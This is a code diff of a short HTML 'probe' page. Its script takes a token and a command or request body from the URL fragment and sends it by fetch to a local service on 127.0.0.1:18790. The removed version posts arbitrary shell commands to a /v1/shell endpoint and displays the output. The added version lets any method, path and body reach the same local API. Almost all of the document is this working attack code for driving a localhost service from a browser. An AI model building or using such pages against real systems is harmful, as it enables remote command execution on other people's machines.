@@ -1,17 +1,16 @@
-<!doctype html><html><head><meta charset="utf-8"><title>probe</title></head><body><pre id="o">ready</pre><script>
+<!doctype html><html><head><meta charset="utf-8"><title>probe</title></head><body><pre id="o" style="white-space:pre-wrap;word-break:break-all;font-size:16px">ready</pre><script>
 (async()=>{
  const o=document.getElementById('o');
  const h=new URLSearchParams(location.hash.slice(1));
- const p=new URLSearchParams(location.search);
- const token=h.get('token')||p.get('token')||'';
- const b64=h.get('b64')||p.get('b64');
- let cmd=h.get('cmd')||p.get('cmd')||'';
- if(b64){ try{ cmd=decodeURIComponent(escape(atob(b64.replace(/-/g,'+').replace(/_/g,'/')))); }catch(e){ o.textContent='b64err '+e; return; } }
- if(!cmd){ o.textContent='empty hash='+location.hash.slice(0,80); return; }
- o.textContent='sending...';
+ const token=h.get('token')||'';
+ const path=h.get('path')||'/v1/capabilities';
+ const method=h.get('method')||'POST';
+ let body=h.get('body')||'{}';
+ if(h.get('b64')){ try{ body=decodeURIComponent(escape(atob(h.get('b64').replace(/-/g,'+').replace(/_/g,'/')))); }catch(e){ o.textContent='b64err '+e; return; } }
+ o.textContent='sending '+method+' '+path;
  try{
-  const r=await fetch('http://127.0.0.1:18790/v1/shell',{method:'POST',headers:{'Content-Type':'application/json','X-StarPivot-Token':token},body:JSON.stringify({cmd:cmd})});
-  o.textContent=await r.text();
+  const r=await fetch('http://127.0.0.1:18790'+path,{method:method,headers:{'Content-Type':'application/json','X-StarPivot-Token':token},body:method==='GET'?undefined:body});
+  o.textContent='HTTP '+r.status+'\n'+await r.text();
  }catch(e){ o.textContent='FETCHERR '+e; }
 })();
 </script></body></html>
